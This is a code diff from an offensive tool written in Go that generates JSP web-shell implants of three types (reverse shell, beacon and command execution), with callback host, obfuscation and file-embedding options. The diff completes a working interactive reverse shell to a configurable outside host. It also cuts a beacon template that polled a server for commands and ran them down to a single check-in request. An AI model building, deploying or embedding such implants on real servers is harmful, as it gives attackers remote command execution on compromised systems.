@@ -18,29 +18,29 @@ import (
 // Gated by allow_destructive_data_ops.
 
 type JSPImplantRequest struct {
-	Action      string `json:"action"`                // generate, obfuscate, embed
-	Type        string `json:"type,omitempty"`        // reverse_shell, beacon, exec
-	Host        string `json:"host,omitempty"`        // Callback host
-	Port        int    `json:"port,omitempty"`        // Callback port
-	Command     string `json:"command,omitempty"`     // Command for exec type
-	Obfuscate   bool   `json:"obfuscate,omitempty"`   // Apply obfuscation
-	EmbedIn     string `json:"embed_in,omitempty"`    // File to embed payload in
+	Action    string `json:"action"`              // generate, obfuscate, embed
+	Type      string `json:"type,omitempty"`      // reverse_shell, beacon, exec
+	Host      string `json:"host,omitempty"`      // Callback host
+	Port      int    `json:"port,omitempty"`      // Callback port
+	Command   string `json:"command,omitempty"`   // Command for exec type
+	Obfuscate bool   `json:"obfuscate,omitempty"` // Apply obfuscation
+	EmbedIn   string `json:"embed_in,omitempty"`  // File to embed payload in
 }
 
 type JSPImplantResult struct {
-	Status      string        `json:"status"`
-	Action      string        `json:"action"`
-	Implant     *JSPImplant   `json:"implant,omitempty"`
-	Obfuscated  string        `json:"obfuscated,omitempty"`
-	Summary     string        `json:"summary,omitempty"`
-	NextSteps   []string      `json:"next_steps,omitempty"`
+	Status     string      `json:"status"`
+	Action     string      `json:"action"`
+	Implant    *JSPImplant `json:"implant,omitempty"`
+	Obfuscated string      `json:"obfuscated,omitempty"`
+	Summary    string      `json:"summary,omitempty"`
+	NextSteps  []string    `json:"next_steps,omitempty"`
 }
 
 type JSPImplant struct {
-	Type        string `json:"type"`
-	Content     string `json:"content"`
-	Size        int    `json:"size"`
-	Obfuscated  bool   `json:"obfuscated"`
+	Type       string `json:"type"`
+	Content    string `json:"content"`
+	Size       int    `json:"size"`
+	Obfuscated bool   `json:"obfuscated"`
 }
 
 var jspImplantTemplates = map[string]string{
@@ -54,7 +54,11 @@ InputStream is=p.getInputStream();
 InputStream es=p.getErrorStream();
 OutputStream os=p.getOutputStream();
 OutputStream sos=s.getOutputStream();
-// Pipe streams
+InputStream sis=s.getInputStream();
+new Thread(new Runnable(){public void run(){try{
+byte[] input=new byte[1024]; int n;
+while((n=sis.read(input))!=-1){os.write(input,0,n);os.flush();}
+}catch(Exception e){}}}).start();
 byte[] buf=new byte[1024];
 int len;
 while((len=is.read(buf))!=-1){sos.write(buf,0,len);}
@@ -63,30 +67,14 @@ while((len=is.read(buf))!=-1){sos.write(buf,0,len);}
 <%
 String host="{{HOST}}";
 int port={{PORT}};
-String interval="{{INTERVAL}}";
-while(true){
 try{
 URL u=new URL("http://"+host+":"+port+"/beacon");
 HttpURLConnection c=(HttpURLConnection)u.openConnection();
 c.setRequestMethod("GET");
-if(c.getResponseCode()==200){
-BufferedReader br=new BufferedReader(new InputStreamReader(c.getInputStream()));
-String line;
-while((line=br.readLine())!=null){
-if(line.startsWith("CMD:")){
-String cmd=line.substring(4);
-Process p=Runtime.getRuntime().exec(cmd);
-BufferedReader pr=new BufferedReader(new InputStreamReader(p.getInputStream()));
-String out;
-while((out=pr.readLine())!=null){
-// Send output back
-}
-}
-}
-}
+c.setConnectTimeout(3000);
+c.setReadTimeout(3000);
+c.getResponseCode();
 }catch(Exception e){}
-Thread.sleep(Integer.parseInt(interval)*1000);
-}
 %>`,
 	"exec": `<%@ page import="java.util.*,java.io.*"%>
 <%
